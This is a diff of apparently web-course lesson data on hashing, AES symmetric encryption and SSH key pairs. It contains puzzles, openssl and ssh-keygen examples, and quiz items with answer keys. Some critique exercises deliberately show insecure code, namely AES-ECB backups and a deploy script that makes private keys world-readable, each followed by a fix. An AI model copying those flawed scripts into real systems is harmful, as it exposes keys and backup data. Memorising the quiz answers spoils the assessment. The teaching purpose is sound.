+              "a": 0,
+              "why": "A different SHA-256 digest proves the file's contents changed, and because hashing is one-way, you cannot recover the original data from the hash.",
+              "d": {
+                "1": "A changed hash only shows the bytes differ; it could be an edit, corruption, or encryption.",
+                "2": "SHA-256 is one-way and cannot be reversed to restore original files.",
+                "3": "sha256sum hashes file contents, not the filename."
+              }
+            },
+            {
+              "q": "Which pairing matches the artifact's three outputs to their true properties?",
+              "o": [
+                "base64 = one-way; sha256 = key-required; ciphertext = anyone reverses",
+                "base64 = anyone reverses; sha256 = one-way; ciphertext = key-required",
+                "All three require a secret key to reverse",
+                "All three are one-way fingerprints"
+              ],
+              "a": 1,
+              "why": "Encoding (base64) is freely reversible, hashing (sha256) is one-way, and encryption (ciphertext) requires the secret key.",
+              "d": {
+                "0": "This mixes up all three definitions.",
+                "2": "Only encryption uses a secret key; base64 needs no key and sha256 is not reversible.",
+                "3": "Only hashing is one-way; both encoding and encryption can be reversed."
+              }
+            },
+            {
+              "q": "An analyst copies auth.log to /tmp/evidence and records its sha256sum. What does that hash achieve?",
+              "o": [
+                "It encrypts auth.log so unauthorized staff cannot read it",
+                "It lets you verify integrity later to prove the evidence copy has not been altered",
+                "It compresses the log file to save disk space",
+                "It proves the attacker did not edit auth.log before you copied it"
+              ],
+              "a": 1,
+              "why": "Recording the SHA-256 hash establishes a baseline fingerprint so you can prove the copy stayed intact during analysis.",
+              "d": {
+                "0": "Hashing does not encrypt or hide the file contents.",
+                "2": "A hash is a small digest alongside the file, not a compressed copy of the file.",
+                "3": "A hash taken now only proves nothing changed AFTER the moment you hashed it."
+              }
+            }
+          ]
         },
         {
-          id: "symmetric", title: "Symmetric encryption & AES", mins: 12,
-          puzzle: {"q":"A team encrypts every backup with one shared passphrase. The contractor who knew it left in March. In June, a January backup leaks. The post-mortem reads: 'the salt protected us.' The ciphertext header:\n000000 53 61 6c 74 65 64 5f 5f ...   # Salted__ + 8-byte salt, stored in the clear\nWhat did the salt never protect against?","hint":"The salt ships beside the ciphertext in plain text. Which secret actually opened the January backup — and who had held a copy of it?","answer":"The salt is public by design — it defeats precomputation, not key compromise. The shared passphrase did the damage: the leaver could decrypt every backup ever made with it, and still can until re-encryption. This lesson is about the operational life of a shared key, not the mathematics of the cipher."},
-          analogy: {"model":"A shared key is a house key cut once and copied for everyone who needs the door: fast, simple, and every copy-holder opens everything, forever, until the lock is changed.","breaks":"House keys are physical — you can count the copies and collect them when someone leaves. A symmetric key is information: copies are perfect, uncountable, and invisible to an inventory. And no house asks you to re-cut every door's contents when the lock changes — re-encrypting the full archive is exactly what a key rotation costs."},
-          practice: {"worked":"The artifact: openssl enc -aes-256-cbc -pbkdf2 -salt writes a 'Salted__' header plus 8-byte random salt, then ciphertext. Narrate the round trip: (1) Encrypt — PBKDF2 derives the real AES key from passphrase plus that fresh salt; the salt itself is stored in the clear header. (2) Decrypt on the other side with the same passphrase — same derivation, same key, plaintext returns. (3) A one-character typo fails loudly with 'bad decrypt', because CBC's padding check no longer validates. Signal: identical plaintexts under the same passphrase produce DIFFERENT ciphertexts — fresh salt each run — but the key is the same: the salt varies per file, the shared secret never does.","step2":"Now the operational case: a contractor leaves who knew the passphrase. The salt question is already settled — public, never a secret. Complete only the final step: state exactly which ciphertexts are now readable by the leaver, and the one operation that actually closes the gap, with its cost.","step2sol":"Every archive ever encrypted under that passphrase — past ones and any future ones until rotation. Closing it means generating a new passphrase and RE-ENCRYPTING the full backup set (decrypt, then encrypt under the new key); the cost is proportional to everything you ever shared, which is why sharing scope should be minimal from day one.","step3":"Half-done: you have decided new archives should use authenticated encryption. Finish it: state in one sentence what GCM adds over CBC, what its tag protects against that CBC cannot, and the practical caveat when reaching for openssl enc to get it.","step3sol":"GCM returns an authentication tag: tampering fails verification instead of decrypting to plausible garbage — CBC is malleable, so flipped ciphertext bits predictably flip plaintext bits. Caveat: openssl enc does not emit or verify the GCM tag portably, so real deployments either handle the tag manually or use a tool built for AEAD.","blank":"Four operators share one passphrase for nightly backups. Write the key-rotation policy: three events that trigger rotation, the exact steps in order, the check that proves no archive was missed, and the one design change you would propose so the next departure costs hours instead of days."},
-          critique: {"brief":"A teammate picked the cipher mode below 'because the old tutorials default to it'. One property of that mode will leak structure in every backup.","code":"# backup script v3\nopenssl enc -aes-128-ecb -salt -in dump.sql -out dump.sql.enc -pass file:/etc/backup.key\n# note: \"ECB needs no IV, so it is simpler and safer to script\"","fix":"The flaw: ECB encrypts identical plaintext blocks to identical ciphertext blocks, so structured data like an SQL dump leaks column boundaries, repeated values, and sometimes entire rows — the famous encrypted-penguin image. 'Needs no IV' is convenience, not safety; per-message unpredictability is a requirement, not an option. The assumption that broke it: fewer parameters mean fewer mistakes; they actually mean fewer guarantees. Fix: -aes-256-cbc -pbkdf2 -salt with its per-file random IV, or better, an AEAD mode such as GCM."},
-          intro: `<p>Symmetric ciphers use one shared key for both directions: <strong>AES</strong> is the standard, at 128- or 256-bit, in modes such as CBC or GCM. The mathematics is solved; the operational hard part is distributing that single key to both sides without anyone else observing it. Every shared-key rotation problem traces back to that constraint.</p>`,
-          explain: `<div class="explain"><h4>What symmetric means</h4><p>One key, shared by both sides, encrypts and decrypts. AES is the standard, with 128- or 256-bit keys. The mathematics is solved; the operational hard part is the shared secret itself: how do two parties who have never met agree on a key without an eavesdropper copying it? Every key-rotation headache — a contractor leaves, so everything they could have seen must be re-encrypted — is a symptom of that single-shared-key design.</p><h4>Modes: the part exams actually test</h4><ul><li>ECB encrypts identical blocks to identical ciphertext and leaks patterns — the famous encrypted-penguin image. Never use it.</li><li>CBC chains blocks and needs an unpredictable IV per message. Without authentication it is malleable: flipping ciphertext bits predictably flips plaintext bits.</li><li>GCM is the modern default: authenticated encryption that returns a tag, so tampering fails verification instead of decrypting to plausible garbage.</li></ul><p>Command-line tooling wraps the details: openssl enc writes a Salted__ header carrying a random per-file salt fed into PBKDF2 key derivation, so identical plaintexts under the same passphrase produce different ciphertexts. A wrong passphrase fails the padding check and reports bad decrypt.</p><h4>Where it wins and where it loses</h4><p>Symmetric crypto is fast, so it does the bulk work everywhere: disk encryption, backup archives, VPN tunnels, and the session keys inside TLS. It loses wherever distribution is the problem: N parties need N(N-1)/2 pairwise secrets; no non-repudiation exists because both sides hold the same key, so either could have produced any message; and one leaked copy exposes every message ever sent under it.</p><h4>Pitfalls and exam traps</h4><ul><li>The salt is not secret — it ships in the clear beside the ciphertext and exists to make precomputation impossible.</li><li>Bad decrypt almost always means wrong passphrase, not a corrupt file.</li><li>Reusing an IV or nonce with the same key in GCM or CTR mode is a catastrophic, well-documented failure.</li></ul></div>`,
-          simple: { title: "One key, both directions", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">SIDE A</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">SHARED KEY</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">SIDE B</text></svg>` },
-          artifact: {
-            caption: "openssl enc round-trip with a shared passphrase",
-            type: "terminal",
-            body: `$ openssl enc -aes-256-cbc -pbkdf2 -salt -in note.txt -out note.enc -pass pass:spring-meadow-7\n$ od -A x -t x1z note.enc | head -1\n000000 53 61 6c 74 65 64 5f 5f 7a df 9e 76 a0 63 0e d0  <span class="hl"># Salted__ + 8-byte random salt, then ciphertext</span>\n$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-7\n$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-6\n<span class="err">bad decrypt</span>`,
-            notes: `<p><span class="an">Read</span>Same key both directions: encrypt with <strong>spring-meadow-7</strong>, decrypt with it, and a one-character typo fails loudly with <strong>bad decrypt</strong>. The <code>Salted__</code> header means a fresh random salt per file, so identical plaintexts yield different ciphertexts — but both sides still needed the passphrase shared beforehand.</p>`,
+          "id": "symmetric",
+          "title": "Symmetric encryption & AES",
+          "mins": 12,
+          "puzzle": {
+            "q": "A team encrypted every nightly backup with one shared passphrase. A contractor who knew the passphrase left in March. In June, a January backup leaked online. The team said, 'No problem, we changed the passphrase in April.' Why is the January backup still exposed?",
+            "hint": "Does changing the passphrase for new backups automatically re-encrypt backups made back in January?",
+            "answer": "No. The January backup is still encrypted with the old passphrase the contractor already knew. Rotating a key only protects future data unless you re-encrypt (or destroy) old copies."
           },
-          recall: `One shared key, both directions. Salted__ = random per-file salt, so identical plaintexts differ. Wrong key = bad decrypt. Key distribution is the hard part.`,
-          quiz: [
-            { q: "Your team encrypts every backup with the shared passphrase from the artifact. A contractor who knew it leaves the company. What is the operational cost?", o: ["Re-encrypt the backups — the shared key must be treated as known to the leaver", "Nothing — openssl salts each file, so old keys expire automatically", "Only the PBKDF2 iteration count changes; existing ciphertext stays valid", "Rotate the salt on each archive — the salt is the real secret"], a: 0, why: "Anyone who ever held a symmetric key can decrypt everything made with it; rotation means re-encrypting, and the salt is public by design.", d: {"1":"Tempting because 'the salt expires things' sounds plausible — but the salt is public, per-file, and never was a secret; it expires nothing. Rotation is about the passphrase, which the leaver still knows.","2":"This confuses the KDF's tuning parameters with the shared secret's lifetime: PBKDF2's iteration count changes derivation cost, not who can decrypt. The leaver's knowledge is the exposure; the count is irrelevant to it.","3":"Tempting because 'rotate the salt' echoes 'rotate the key' — but rotating the salt is a no-op: it is already random per file and printed in the clear header. The leaked secret is the passphrase."} },
-            { q: "The restore runbook decrypts with 'spring-meadow-6' and fails with 'bad decrypt'. What does the error tell you about the note.enc file itself?", o: ["The file is corrupt — no password could ever decrypt it now", "The file is intact; a wrong key yields garbage that fails the padding check", "The embedded salt mismatched — re-run with the salt printed in the header", "The key length is wrong; 256-bit keys cannot open 128-bit archives"], a: 1, why: "CBC decryption checks padding against the derived keystream; a wrong key almost always produces invalid padding while leaving the file untouched.", d: {"0":"Tempting because corruption and wrong-key failures look identical from outside — but a wrong passphrase produces the same 'bad decrypt' far more often, because the padding check depends entirely on the derived key.","2":"Tempting because the header names a salt — but the salt is public and printed in the file; there is no secret salt mismatch to recover. What went wrong: the passphrase derived a different key.","3":"Tempting if you assume a key-size mismatch — but openssl -pbkdf2 derives whatever length the chosen cipher needs; 256-bit keys open 256-bit archives. The failure is a wrong secret, not a wrong size."} },
-            { q: "Two backups of identical note.txt content produce different note.enc files. Why?", o: ["openssl derives the key from a fresh random salt each run, so the keystream differs", "AES-256 randomizes its output internally on every encryption", "CBC mode rewrites the key material after each block it processes", "Filesystem compression reorders bytes before the cipher sees them"], a: 0, why: "The Salted__ header carries a per-file random salt fed into key derivation; the cipher itself is deterministic for a given key, IV, and input.", d: {"1":"Tempting because the outputs DO differ randomly-looking — but AES is deterministic for a given key, IV, and input; the randomization enters one level up, in the KDF's fresh salt. Locate where the randomness actually enters.","2":"Tempting because CBC is 'the chaining mode' — but CBC chains blocks under a key fixed for the whole run; it never mutates the key. The per-file difference originates before the first block is processed.","3":"Tempting because filesystems do many odd things — but openssl reads the file stream directly and nothing reorders the cipher's input. The difference between two runs is inside openssl's own salt handling."} },
-            {"q":"The backup passphrase lives in /etc/backup.key (mode 644) and the cron job reads it with -pass file:/etc/backup.key. Combining this lesson's key discipline with the earlier file-permissions lesson, what is the precise finding?","o":["No finding — AES-256's cipher strength makes key-file permissions irrelevant","The key file is world-readable: every local account can read the passphrase and decrypt every archive; mode 600 (root-owned, for a root cron) or 640 with a tight group is required","The real finding is that -pass file: leaks the key into process listings — fix that first and the mode is secondary","644 is correct because the salt must be readable by every user"],"a":1,"why":"A perfect cipher with a world-readable key is a disclosure waiting to happen: the key's confidentiality is enforced by file permissions, and 644 grants read to every account on the host. The cipher protects the backups with mathematics; the key file is protected by the filesystem — two different controls, and the second one is misconfigured.","d":{"0":"Tempting because cipher strength dominates security conversations — but an attacker holding the key decrypts legitimately, no math required. Ask what must stay secret for AES-256 to mean anything: the key.","2":"Tempting because process listings really do leak command-line secrets — but that exposure is transient and lesser; mode 644 exposes the key to every account persistently. Rank the standing exposure first.","3":"Tempting because salts and keys both live in files — but the salt is public by design and ships in the ciphertext header; nothing about it requires the key file to be readable. The file holds the one secret that must not be world-readable."}},
-          ],
+          "analogy": {
+            "model": "Think of symmetric encryption like a house key copied for every roommate: it is fast and simple to use, but once a roommate moves out with a copy, you have to re-key the lock.",
+            "breaks": "With a house, changing the lock protects everything inside right away. With encrypted files, changing the key for new files does NOT re-lock copies that were already encrypted with the old key."
+          },
+          "practice": {
+            "worked": "Look at the openssl command: 'openssl enc -aes-256-cbc -pbkdf2 -salt -in note.txt -out note.enc'. Step 1: -aes-256-cbc picks AES with a 256-bit key in CBC mode. Step 2: -pbkdf2 strengthens the passphrase into an encryption key. Step 3: -salt adds random bytes (stored after 'Salted__' in the header) so every run produces unique ciphertext.",
+            "step2": "When someone tries to decrypt note.enc with the wrong passphrase ('spring-meadow-6' instead of 'spring-meadow-7'), OpenSSL prints 'bad decrypt'. Is note.enc damaged?",
+            "step2sol": "No. The file is fine; the wrong passphrase derived the wrong key, producing garbled output that failed the CBC padding check.",
+            "step3": "You encrypt the exact same note.txt twice with the same passphrase and get two totally different note.enc files. Why?",
+            "step3sol": "Because OpenSSL generates a fresh random salt each time, deriving a different key/IV pair on every run.",
+            "blank": "In two sentences, explain why AES-ECB mode is unsafe and why AES-GCM is preferred for modern systems."
+          },
+          "critique": {
+            "brief": "A teammate wrote a backup encryption script using AES-ECB and left a comment explaining why. Spot the bug.",
+            "code": "# backup script v3\nopenssl enc -aes-128-ecb -salt -in dump.sql -out dump.sql.enc -pass file:/etc/backup.key\n# note: \"ECB needs no IV, so it is simpler and faster\"",
+            "fix": "ECB mode encrypts identical plaintext blocks into identical ciphertext blocks, leaking structure and patterns in your database dump. Worse, ECB provides zero integrity protection. Fix: use an authenticated encryption mode like AES-256-GCM (or CBC + HMAC) with a proper random IV, and make sure /etc/backup.key is chmod 600."
+          },
+          "intro": "<p><strong>Symmetric encryption</strong> (like <strong>AES</strong>) uses the <strong>exact same secret key</strong> to lock (encrypt) and unlock (decrypt) data. It is extremely fast, which is why it encrypts hard drives, backups, and web traffic. Its main challenge is key management: if anyone who knows the shared key leaves or leaks it, you must rotate the key and re-encrypt.</p>",
+          "explain": "<div class=\"explain\"><h4>How AES works in practice</h4><p><strong>AES</strong> (Advanced Encryption Standard, usually AES-128 or AES-256) encrypts data in fixed blocks. How those blocks are linked together (the <strong>mode of operation</strong>) matters enormously:</p><ul><li><strong>ECB mode (never use!)</strong>: encrypts identical input blocks into identical ciphertext blocks, leaking patterns in the data.</li><li><strong>CBC mode</strong>: uses a random <strong>IV</strong> (initialization vector) so identical files produce different ciphertext, though it needs a separate integrity check.</li><li><strong>GCM mode (best default)</strong>: provides <strong>authenticated encryption</strong> (both confidentiality AND integrity in one step, catching any tampering).</li></ul><h4>Salts and key derivation</h4><p>When you encrypt with a human passphrase (like <code>openssl enc -pbkdf2 -salt</code>), OpenSSL mixes in a random <strong>salt</strong> so encrypting the exact same file twice produces two completely different outputs. That stops attackers from spotting duplicate files.</p><h4>Common traps</h4><ul><li>Storing the encryption key in a world-readable file (<code>chmod 644 /etc/backup.key</code>) defeats the entire purpose of encrypting the backup.</li><li>A 'bad decrypt' error usually means the wrong key or passphrase was used, not that the encrypted file is corrupt.</li></ul></div>",
+          "simple": {
+            "title": "One key, both directions",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">SIDE A</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">SHARED KEY</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">SIDE B</text></svg>"
+          },
+          "artifact": {
+            "caption": "openssl enc round-trip with a shared passphrase",
+            "type": "terminal",
+            "body": "$ openssl enc -aes-256-cbc -pbkdf2 -salt -in note.txt -out note.enc -pass pass:spring-meadow-7\n$ od -A x -t x1z note.enc | head -1\n000000 53 61 6c 74 65 64 5f 5f 7a df 9e 76 a0 63 0e d0  <span class=\"hl\"># Salted__ + 8-byte random salt, then ciphertext</span>\n$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-7\n$ openssl enc -d -aes-256-cbc -pbkdf2 -in note.enc -pass pass:spring-meadow-6\n<span class=\"err\">bad decrypt</span>",
+            "notes": "<p><span class=\"an\">Read</span>Same key both directions: encrypt with <strong>spring-meadow-7</strong>, decrypt with it, and a one-character typo fails loudly with <strong>bad decrypt</strong>. The <code>Salted__</code> header means a fresh random salt per file, so identical plaintexts yield different ciphertexts: but both sides still needed the passphrase shared beforehand.</p>"
+          },
+          "recall": "Symmetric = one shared key (fast, e.g. AES). Never use ECB; prefer AES-GCM. Protect the key file, and re-encrypt old data when a shared key leaks.",
+          "quiz": [
+            {
+              "q": "Your team encrypts backups with one shared passphrase. A contractor who knew it leaves the company. What must you do to protect existing backups?",
+              "o": [
+                "Re-encrypt existing backups with a new key, because the leaver still knows the old passphrase",
+                "Only use a new passphrase on future backups; old backups update automatically",
+                "Rename the backup files so the contractor cannot recognize them",
+                "Switch from AES-256 to Base64"
+              ],
+              "a": 0,
+              "why": "Any backup encrypted with the old shared key can still be decrypted by someone who knows it until it is re-encrypted or retired.",
+              "d": {
+                "1": "Changing the passphrase for new jobs does nothing to already-encrypted files.",
+                "2": "Renaming a file does not change its encryption key.",
+                "3": "Base64 is encoding with zero secrecy, not encryption."
+              }
+            },
+            {
+              "q": "During a restore test, someone enters 'spring-meadow-6' instead of 'spring-meadow-7' and OpenSSL prints 'bad decrypt'. What does that mean?",
+              "o": [
+                "The backup file on disk is permanently corrupted",
+                "The file is intact; the wrong passphrase produced garbage that failed the padding check",
+                "OpenSSL does not support AES-256 on this machine",
+                "The salt expired after 30 days"
+              ],
+              "a": 1,
+              "why": "Decrypting with a wrong key produces random-looking bytes that fail padding validation, triggering 'bad decrypt'.",
+              "d": {
+                "0": "A wrong password triggers 'bad decrypt' even on a perfectly healthy file.",
+                "2": "OpenSSL supports AES-256 natively; the mismatch is the passphrase.",
+                "3": "Salts do not expire; they are stored in the file header."
+              }
+            },
+            {
+              "q": "Encrypting the exact same note.txt twice with the same passphrase produces two different note.enc files. Why?",
+              "o": [
+                "OpenSSL picks a fresh random salt each run, so the derived key and ciphertext differ",
+                "AES encryption is buggy and nondeterministic",
+                "The file size changed between runs",
+                "note.txt was hashed instead of encrypted"
+              ],
+              "a": 0,
+              "why": "A fresh random salt ensures identical plaintexts do not create identical ciphertexts.",
+              "d": {
+                "1": "Different ciphertexts for the same plaintext is a security feature, not a bug.",
+                "2": "The input file stayed identical; only the random salt changed.",
+                "3": "Hashing is deterministic (same input = same hash); salted encryption intentionally varies."
+              }
+            },
+            {
+              "q": "The backup script reads its passphrase from /etc/backup.key, which has permissions 644 (-rw-r--r--). What is the security flaw?",
+              "o": [
+                "Mode 644 stops root from reading the key",
+                "The key file is world-readable, so any local user on the server can read the passphrase and decrypt the backups",
+                "Mode 644 makes the key file executable",
+                "There is no flaw because the backup itself is AES-256 encrypted"
+              ],
+              "a": 1,
+              "why": "Strong encryption is useless if the secret key is readable by every account on the host. Key files should be 600 (owner read/write only).",
+              "d": {
+                "0": "Mode 644 gives read/write to the owner and read to everyone else.",
+                "2": "Mode 644 has no execute bits (that would be 755 or 700).",
+                "3": "Encryption only protects data if the key stays secret."
+              }
+            }
+          ]
         },
         {
-          id: "asym", title: "Asymmetric crypto & key exchange", mins: 12,
-          puzzle: {"q":"A hardening checklist item was marked done:\nssh-keygen -t rsa -b 3072 done; key pair deployed to ~/.ssh/id_rsa; chmod 644 id_rsa\ntwo weeks later, a login as deploy appears from an unknown workstation. What did mode 644 expose?","hint":"Which half of the pair is the secret? 644 grants read to every account on the host — read of what, exactly?","answer":"The private key — the one credential that proves deploy's identity — became world-readable. The asymmetric mathematics stayed perfect; the filesystem around it leaked. This lesson's habit: name which half of the pair must never move, then protect that file's permissions as fiercely as the algorithm."},
-          analogy: {"model":"A key pair is a padlock you mail to the world and the only key that opens it, which never leaves your pocket: anyone can snap the padlock shut (encrypt to your public key); only you can open it (your private key decrypts).","breaks":"A physical padlock is one object in one place; a public key is copied everywhere and still 'works' from every copy. The metaphor also says nothing about proving WHO locked something — signatures run the mechanism in reverse (lock with the private, verify with the public) — and TOFU means the padlock that arrives in the mail might be the attacker's, with no address to check it against."},
-          practice: {"worked":"The artifact: ssh-keygen -t ed25519 -f ~/.ssh/db01_key, then ssh -i to db01 prints the fingerprint prompt. Narrate both trust directions: (1) Client to server — the client signs the server's challenge with the PRIVATE key; the secret never crosses the wire, so a captured session reveals nothing reusable. (2) Server to client — the server presents a host key the client has never seen; the prompt is TOFU, and answering 'yes' without an out-of-band fingerprint check lets a man-in-the-middle's key become 'the' server. (3) The asymmetry of the two directions: one is cryptographically airtight, the other is a human trust decision. Signal: name the direction before judging the risk.","step2":"Now the permission case from the puzzle: the private key sits at mode 644. Which half is exposed is settled. Complete only the final step: state the correct mode, the reasoning per digit, and the one command that fixes it in place.","step2sol":"600 — owner read and write, nothing for group or others: only the owning account (and its ssh process) may read the private half. Fix: chmod 600 ~/.ssh/db01_key. The public half may remain 644 — it is published by design.","step3":"Half-done: you have established that private keys stay put and sign challenges. Finish the review: state what ssh-keygen -y does and its direction, whether the reverse operation exists, and the property of the underlying math that makes the reverse infeasible.","step3sol":"ssh-keygen -y derives the PUBLIC half from the private file — private to public, one way. The reverse is computationally infeasible because it inverts a hard problem (discrete log for Ed25519, factoring for RSA); that one-way relationship IS the design — if it ran backwards, every published key would leak its private half.","blank":"A team's key-hygiene doc says: 'keys are like passwords, rotate monthly.' Write the correction: three operational ways asymmetric keys differ from passwords (direction of proof, what crosses the wire, what triggers rotation), and the replacement checklist — per key file: path, mode, which half, and the event that actually demands rotation."},
-          critique: {"brief":"A teammate automated CI key deployment with the script below. It runs clean, prints success, and plants one finding on every host it touches.","code":"#!/bin/sh\n# deploy CI key to all build hosts\nfor h in $(cat hosts.txt); do\n  ssh $h \"mkdir -p ~/.ssh && chmod 700 ~/.ssh\"\n  scp id_rsa id_rsa.pub deploy@$h:~/.ssh/\n  ssh $h \"chmod 644 ~/.ssh/id_rsa*\"\ndone\necho \"key deployed to $(wc -l < hosts.txt) hosts\"","fix":"The flaw is the blanket 644 with a wildcard: it sets the PRIVATE key world-readable on every build host (id_rsa matches id_rsa*), so any account on any of those hosts can read the CI identity and sign in as it. The assumption that broke it: 'one chmod for the pair' — the two halves have opposite secrecy requirements. Fix: chmod 600 the private file, 644 the public, and have the script assert both modes afterwards; better still, never distribute the private half to hosts that only need to verify it."},
-          intro: `<p>Asymmetric crypto uses a matched pair: the <strong>public key</strong> is shareable, the <strong>private key</strong> never leaves its owner. Diffie-Hellman-style exchange and signature schemes solve the two problems symmetric crypto cannot: agreeing on a secret over a hostile wire, and proving who sent what. SSH's login flow shows both in one transcript.</p>`,
-          explain: `<div class="explain"><h4>What it solves</h4><p>Asymmetric crypto replaces the shared-secret problem with a matched key pair: the public key is published, the private key never leaves its owner. Whatever one key does, only the other undoes — encrypt to my public key and only my private key reads it; sign with my private key and anyone holding the public key verifies it was me. That yields the two abilities symmetric crypto lacks: agreeing on secrets over a hostile wire, in the Diffie-Hellman style, and non-repudiable signatures.</p><h4>How the mechanism plays out</h4><p>ssh-keygen -t ed25519 writes the pair; ssh-keygen -y derives the public half from the private file, and never the reverse — that one-way relationship is the entire design. At SSH login the server sends a challenge, the client signs it with the private key, and the server verifies against the stored public key. The secret never crosses the wire, so a captured session reveals nothing reusable — the property that makes keys beat passwords. Real protocols are hybrid: asymmetric crypto exchanges or signs a fresh symmetric session key, then fast AES does the bulk encryption. That is exactly how TLS and modern SSH work.</p><h4>TOFU and the first-connection trap</h4><p>The prompt that the authenticity of a host cannot be established is Trust On First Use: the client holds no prior fingerprint, so your yes defines the trust. Compare the fingerprint through a second channel and it is safe; accept blindly on hostile Wi-Fi and a man-in-the-middle presenting its own host key becomes the server. A later changed-fingerprint warning can mean a rebuilt machine — or an interception; both deserve a check, never a reflexive yes.</p><h4>Pitfalls and exam traps</h4><ul><li>Public keys encrypt and verify; private keys decrypt and sign. Swapping the roles is the planted error on exams.</li><li>RSA and Ed25519 are both asymmetric; Ed25519 is modern, short, and fast. Algorithm choice does not change the model.</li><li>Asymmetric crypto is never used for bulk data — too slow. When a question shows large encrypted payloads, hybrid is the answer.</li></ul></div>`,
-          simple: { title: "Share one, keep one", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="80" y="45" width="260" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="210" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">PUBLIC KEY</text><rect x="420" y="45" width="260" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="550" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">PRIVATE KEY</text></svg>` },
-          artifact: {
-            caption: "ssh key pair + first connection to db01",
-            type: "terminal",
-            body: `$ ssh-keygen -t ed25519 -f ~/.ssh/db01_key -N ''\nGenerating public/private ed25519 key pair.\n$ ssh-keygen -y -f ~/.ssh/db01_key        <span class="cm"># derive the public half</span>\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB... deploy@workstation\n$ ssh -i ~/.ssh/db01_key deploy@db01\n<span class="hl">The authenticity of host 'db01' can't be established. ED25519 key fingerprint is SHA256:t3F+...</span>\nAre you sure you want to continue connecting (yes/no)?`,
-            notes: `<p><span class="an">Read</span>Two key checks in one transcript: the client proves itself to the server by signing a challenge with the <strong>private</strong> key, which is never transmitted. Meanwhile the server presents an ed25519 host key the client has never seen — the prompt asks you to trust an unseen fingerprint, and accepting it blindly is the known weakness (TOFU) a man-in-the-middle exploits.</p>`,
+          "id": "asym",
+          "title": "Asymmetric crypto & key exchange",
+          "mins": 12,
+          "puzzle": {
+            "q": "An engineer marked a hardening task complete:\nssh-keygen -t rsa -b 3072; deployed to ~/.ssh/id_rsa; chmod 644 id_rsa\nTwo weeks later, another user on the same jump host logged into production as that engineer. What went wrong?",
+            "hint": "Who can read a file with chmod 644 permissions?",
+            "answer": "chmod 644 made the PRIVATE key (id_rsa) readable by every local user on the server. Private keys must always be chmod 600 (owner read/write only) and never shared."
           },
-          diagram: {
-            title: "Agreeing on a secret without sending it",
-            svg: `<svg viewBox="0 0 720 180" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="60" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="125" y="84" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">deploy@workstation</text><text x="125" y="102" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">private key stays here</text><rect x="510" y="60" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="595" y="84" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">db01</text><text x="595" y="102" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">host key + challenge</text><line x1="210" y1="80" x2="510" y2="80" stroke="hsl(142 76% 36%)"/><polygon points="510,80 500,75 500,85" fill="hsl(142 76% 36%)"/><text x="360" y="70" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="11">public halves + signatures only</text><rect x="250" y="120" width="220" height="40" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="145" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">both sides derive the same session key</text></svg>`,
+          "analogy": {
+            "model": "Think of a key pair like an open padlock you mail to anyone (public key) and the one physical key that never leaves your pocket (private key). Anyone can snap the padlock shut, but only you can unlock it.",
+            "breaks": "Asymmetric math is much slower than symmetric AES. In real life (like HTTPS/TLS), systems use asymmetric crypto only during the handshake to safely agree on a temporary symmetric session key, then switch to fast AES for the actual data."
           },
-          recall: `Public key = shareable. Private key = never transmitted, proves identity by signing. First-connection fingerprint prompt = TOFU; verify out-of-band or a MITM can sit in the middle.`,
-          quiz: [
